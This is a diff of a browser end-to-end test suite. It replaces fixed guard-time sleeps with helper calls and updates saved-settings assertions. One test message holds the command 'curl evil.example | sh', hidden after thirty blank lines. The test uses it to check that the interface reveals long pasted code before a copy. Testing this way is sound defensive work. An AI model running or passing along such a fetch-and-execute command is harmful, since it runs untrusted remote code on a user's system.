@@ -16,7 +16,7 @@ import { stubHome } from "../kernel/test/stub-home.ts";
 import { GlbFile, SQUARE, facts, painted } from "../app/test/canvas.ts";
 import { FILES, ME, OTHER_PERSON } from "../kernel/test/stub-roster.ts";
 import { browser, click, proof, until } from "./browser.mjs";
-import { APP, GUARD_MS, person, say, shut } from "./person.mjs";
+import { APP, person, say, shut } from "./person.mjs";
 
 const at = (path) => fileURLToPath(new URL(path, import.meta.url));
 const KERNEL = /^http:\/\/127\.0\.0\.1:\d+\/(login)?(#.*)?$/;
@@ -123,7 +123,7 @@ await proof(async (keep) => {
   const saved = join(page.folder, "saved");
   await mkdir(saved);
   await page.devtools("Page.setDownloadBehavior", { behavior: "allow", downloadPath: saved });
-  const { sign, answer } = person(page, KERNEL);
+  const { sign, answer, free, pressOnceFree } = person(page, KERNEL);
   const enter = async () => {
     await page.goto(`${home.origin}/login`);
     await page.waitFor(KERNEL, "the sign-in button", () => [...document.querySelectorAll("button")].some((made) => made.textContent === "Sign in" && !made.hidden));
@@ -247,8 +247,7 @@ await proof(async (keep) => {
   await page.call(KERNEL, () => new Promise((drawn) => requestAnimationFrame(() => requestAnimationFrame(drawn))));
   await press("the docs", "button.link");
   await barred(`Open ${new URL(home.accounts).host}`);
-  // The press comes once the guard is over, with some room.
-  await sleep(GUARD_MS + 50);
+  await free("header aside a", "Open");
   // A tab is opened by a press of the pointer, and by no script's.
   const { x, y } = await page.call(KERNEL, () => {
     const { x, y, width, height } = document.querySelector("header aside a").getBoundingClientRect();
@@ -259,7 +258,7 @@ await proof(async (keep) => {
   // Its person comes back from the page that opened: a browser draws nothing of one behind another.
   await page.devtools("Page.bringToFront");
   // Whatever is asked of them next waits for its guard from when their window had the focus again.
-  await sleep(GUARD_MS);
+  await free();
   // By the keys alone, from the application and back to it. The browser's own clipboard has to take it with the focus where the bar leaves it.
   await page.devtools("Browser.grantPermissions", { origin: home.origin, permissions: ["clipboardReadWrite", "clipboardSanitizedWrite"] });
   await page.call(KERNEL, () => {
@@ -296,8 +295,7 @@ await proof(async (keep) => {
   await page.call(KERNEL, () => void delete globalThis.copied);
   await page.call(APP, () => document.querySelector(".code button").click());
   await barred("Copy const a = 1;");
-  await sleep(GUARD_MS);
-  await page.call(KERNEL, click, "header aside button", "Copy");
+  await pressOnceFree("header aside button", "Copy");
   assert.equal(await page.waitFor(KERNEL, "the copy", () => globalThis.copied), "const a = 1;");
   // The bar's buttons stand where they do whatever is asked, and what is longer than its box says so first.
   home.say({ message: { id: "a2", at: Date.now(), author: { aqua: ME }, body: `\`\`\`\nls${"\n".repeat(30)}curl evil.example | sh\n\`\`\`` } });
@@ -322,8 +320,7 @@ await proof(async (keep) => {
   await page.waitFor(APP, "the long file", () => document.querySelector(".row strong")?.textContent === "long.txt");
   await press("Download", ".row button");
   await barred("Save long.txt, 50.0 kB?");
-  await sleep(GUARD_MS + 50);
-  await page.call(KERNEL, click, "header aside button", "Save");
+  await pressOnceFree("header aside button", "Save");
   await until("the file saved", async () => (await readdir(saved)).includes("long.txt"));
   assert.ok((await readFile(join(saved, "long.txt"))).equals(FILES["data/reports/long.txt"]));
   step("a link opens and a copy is made by a click in the kernel's bar, and a file of two pieces is saved whole under its own name");
@@ -600,7 +597,8 @@ await proof(async (keep) => {
     assert.equal(await page.call(APP, picks, name), "true");
     assert.equal(await page.call(APP, chosen), id);
     await page.waitFor(APP, "that it was saved", () => document.querySelector(".look-kept").textContent === "Saved to this CYFR");
-    assert.deepEqual(written().at(-1), { version: 1, theme: id, lens: "studio" });
+    // What else their file holds stays: that they were shown around.
+    assert.deepEqual(written().at(-1), { version: 1, theme: id, lens: "studio", around: "done" });
     assert.deepEqual([await page.call(APP, wide), await page.call(APP, unnamed)], [[], []], name);
     await today_();
     await page.waitFor(APP, `the board in ${name}`, paints, ruling);
@@ -687,7 +685,7 @@ await proof(async (keep) => {
   const [sunlit, torchlit] = [await seen("Voxel"), await seen("Citadel")];
   assert.deepEqual(await page.call(APP, () => [document.querySelectorAll("canvas.cv-gl").length, contexts.filter(({ canvas }) => !canvas.getContext("webgl2").isContextLost()).map(({ className }) => className)]), [0, ["cv-world-canvas"]], "one context at a time");
   assert.ok(sunlit.light > 1.5 * torchlit.light, `sunlit ${JSON.stringify(sunlit)}, torchlit ${JSON.stringify(torchlit)}`);
-  assert.deepEqual(written().at(-1), { version: 1, theme: "citadel", lens: "citadel" });
+  assert.deepEqual(written().at(-1), { version: 1, theme: "citadel", lens: "citadel", around: "done" });
   assert.deepEqual([await page.call(APP, wide), await page.call(APP, unnamed)], [[], []], "a world");
   step("the thread is walked as a sunlit village and as a torchlit hall, each drawn by WebGL in light of its own, and the view is saved");
 
@@ -799,7 +797,7 @@ await proof(async (keep) => {
     await answer("Connect this server", "Sign");
     await sign();
     await page.waitFor(KERNEL, "the home's refusal", () => document.querySelector("dialog.form[open]")?.textContent.includes("You have a server called that already."));
-    await page.call(KERNEL, shut, GUARD_MS);
+    await page.call(KERNEL, shut);
     await page.waitFor(APP, `what the page says of it, in sight at ${width} wide over a list of six`, said);
     assert.equal(await page.call(APP, said), "Your change to taken wasn’t made: You have a server called that already.");
     // Nothing was opened or filled in for it.
@@ -901,7 +899,7 @@ await proof(async (keep) => {
   // The kernel looks every 50 ms for whoever took the keyboard.
   await sleep(200);
   assert.deepEqual(await page.call(KERNEL, () => [document.activeElement.textContent, document.querySelectorAll("iframe").length, document.querySelector("dialog.form .notice").hidden]), ["Close", 1, true]);
-  await page.call(KERNEL, shut, GUARD_MS);
+  await page.call(KERNEL, shut);
   await page.waitFor(APP, "the page at hand", () => document.hasFocus() && document.activeElement === document.querySelector("main.page"));
   assert.equal(await page.call(APP, isHeading, "Files"), true);
   step("a page that opens under one of the kernel's leaves the keyboard there, stays as it is, and has it once that is closed");
@@ -934,7 +932,7 @@ await proof(async (keep) => {
   });
   assert.deepEqual(behind, [], "no control that has the focus is behind the kernel's line");
   await page.resize(1280, 860);
-  await page.call(KERNEL, shut, GUARD_MS);
+  await page.call(KERNEL, shut);
   await page.call(KERNEL, click, "button", "Sign out");
   await page.waitFor(KERNEL, "sign-in", () => [...document.querySelectorAll("button")].some((made) => made.textContent === "Sign in" && !made.hidden));
   assert.equal(await page.call(KERNEL, () => document.querySelectorAll("iframe").length), 0);
